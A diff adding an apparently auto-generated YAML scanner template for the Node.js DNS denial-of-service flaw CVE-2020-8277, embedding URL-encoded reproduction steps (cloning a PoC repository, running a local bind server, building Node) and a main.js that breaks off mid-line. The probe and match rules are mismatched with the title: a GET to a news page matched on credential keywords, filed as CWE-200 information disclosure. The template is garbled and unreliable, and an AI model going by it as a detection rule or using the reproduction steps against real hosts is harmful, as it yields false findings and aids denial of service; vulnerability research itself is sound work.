@@ -1,0 +1,140 @@
+Id:
+VulnIde: 'vuln-Tss-5155'
+Name: 'Node.js通过DNS请求实现拒绝服务CVE-2020-8277'
+CVEId: 'CVE-2020-8277'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/news.html?id=4599'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      password
+      username
+      database
+      jdbc:
+      mysql://
+      配置
+      password=
+      DB_PASSWORD
+      api_key
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Node.js通过DNS请求实现拒绝服务CVE-2020-8277
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ENode.js通过DNS请求实现拒绝服务CVE-2020-8277%3C/h1%3E
+  %3Cp%3E近日，Node.js官方发布最新安全版本公告，披露在v12.x，v14.x和v15.x 相应的Node.js版本中存在一处高风险的拒绝服务漏洞(CVE-2020-8277)。受影响的Node.js应用允许攻击者对目标主机发送DNS请求，利用Node.js应用解析大量响应的DNS记录来对目标主机实现拒绝服务攻击。%3C/p%3E
+  %3Cp%3E影响版本：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3ENode.js 12.x: 12.16.3-12.19.1%3C/li%3E
+  %3Cli%3ENode.js 14.x: 14.13.0-14.15.1%3C/li%3E
+  %3Cli%3ENode.js 15.x全部版本%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3EQuick Run：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E# clone this repository
+  $ git clone https://github.com/masahiro331/CVE-2020-8277
+  # run bind
+  $ docker build -t bind-local ./bind
+  # Need TCP fallback
+  $ docker run --rm --name bind -it -p 53:53 -p 53:53/udp bind
+  # use "< v15.2.1" version
+  # If you use fixed version, build node.
+  $ git clone https://github.com/nodejs/node
+  $ git checkout df211208c0
+  $ ./configure
+  $ make -j8
+  $ make install
+  # Run PoC
+  $ node main.js
+  %3C/pre%3E
+  %3Cp%3Emain.js：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E// const SegfaultHandler = require('segfault-handler');
+  // SegfaultHandler.registerHandler('crash.log');
+  const { Resolver } = require('dns');
+  const resolver = new Resolver();
+  resolver.setServers(['127.0.0.1']);
+  x = 0
+  resolver.resolve4('safe.masahiro331.co
+  
+  【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+  【语料来源】xsssql（xsssql/aid-7376）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107376
+  https://github.com/masahiro331/CVE-2020-8277
+  https://github.com/nodejs/node
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Node.js通过DNS请求实现拒绝服务CVE-2020-8277
+    Description: |
+      【语料描述】Node.js通过DNS请求实现拒绝服务CVE-2020-8277
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ENode.js通过DNS请求实现拒绝服务CVE-2020-8277%3C/h1%3E
+      %3Cp%3E近日，Node.js官方发布最新安全版本公告，披露在v12.x，v14.x和v15.x 相应的Node.js版本中存在一处高风险的拒绝服务漏洞(CVE-2020-8277)。受影响的Node.js应用允许攻击者对目标主机发送DNS请求，利用Node.js应用解析大量响应的DNS记录来对目标主机实现拒绝服务攻击。%3C/p%3E
+      %3Cp%3E影响版本：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3ENode.js 12.x: 12.16.3-12.19.1%3C/li%3E
+      %3Cli%3ENode.js 14.x: 14.13.0-14.15.1%3C/li%3E
+      %3Cli%3ENode.js 15.x全部版本%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3EQuick Run：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E# clone this repository
+      $ git clone https://github.com/masahiro331/CVE-2020-8277
+      # run bind
+      $ docker build -t bind-local ./bind
+      # Need TCP fallback
+      $ docker run --rm --name bind -it -p 53:53 -p 53:53/udp bind
+      # use "< v15.2.1" version
+      # If you use fixed version, build node.
+      $ git clone https://github.com/nodejs/node
+      $ git checkout df211208c0
+      $ ./configure
+      $ make -j8
+      $ make install
+      # Run PoC
+      $ node main.js
+      %3C/pre%3E
+      %3Cp%3Emain.js：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E// const SegfaultHandler = require('segfault-handler');
+      // SegfaultHandler.registerHandler('crash.log');
+      const { Resolver } = require('dns');
+      const resolver = new Resolver();
+      resolver.setServers(['127.0.0.1']);
+      x = 0
+      resolver.resolve4('safe.masahiro331.co
+      
+      【判定依据】响应体出现敏感信息特征（配置项/密码/连接串）即判定。
+      【语料来源】xsssql（xsssql/aid-7376）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Information Disclosure (xsssql aid-7376)
+    Description: |
+      [Corpus] Information Disclosure in the component described by the article (aid-7376). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
